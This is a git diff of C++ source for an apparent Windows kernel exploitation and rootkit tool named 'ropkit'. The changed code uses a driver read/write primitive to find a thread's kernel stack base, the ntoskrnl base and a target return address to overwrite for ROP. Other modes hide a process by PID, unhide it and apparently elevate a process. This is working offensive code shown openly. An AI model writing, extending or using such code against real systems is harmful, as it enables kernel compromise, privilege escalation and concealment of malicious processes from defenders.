@@ -12,13 +12,6 @@ int main(int argc, char** argv) {
     printf("if you got this far your driver prim works :)\n");
 
 
-
-    /////test section
-
-
-
-
-
     if (argc < 2) {
         printf("Call like so: ropkit.exe mode value. Curent modes:\n");
         printf("############################################################\n");
@@ -38,6 +31,7 @@ int main(int argc, char** argv) {
     string mode = argv[1];
     if (mode == "dummy") {
         HANDLE getthreadHandle = createdummyThread();
+        Sleep(500);
         DWORD tid = GetThreadId(getthreadHandle);
         if (getthreadHandle == (HANDLE)-1)
         {
@@ -53,8 +47,11 @@ int main(int argc, char** argv) {
         UINT64 stackbase = stackbasefinder(driver, tidaddr);
         printf("stack base of thread: %llx\n", stackbase);
         
-        UINT64 base = getntoskrnlbase(driver);
-        printf("nroskrnlbase: %llx\n", base);
+        UINT64 ntobase = getntoskrnlbase(driver);
+        printf("nroskrnlbase: %llx\n", ntobase);
+
+        UINT64 targetret = targetretaddress(driver, stackbase, ntobase);
+        printf("target return address to overwrite: %llx\n", targetret);
 
    
     }
@@ -67,7 +64,7 @@ int main(int argc, char** argv) {
         printf("or upgrade the same pid by running .\\ropkit.exe upaddr %llx\n", eprocess);
         hideprocessbypid(driver, pid);
     }
-    else if (mode == "unhide" && argc == 3) { //this is totally just a double write lol.
+    else if (mode == "unhide" && argc == 3) { 
         UINT64 addr = stoull(argv[2], nullptr, 16);
         unhidebyaddr(driver, addr);
         printf("patched! \n");
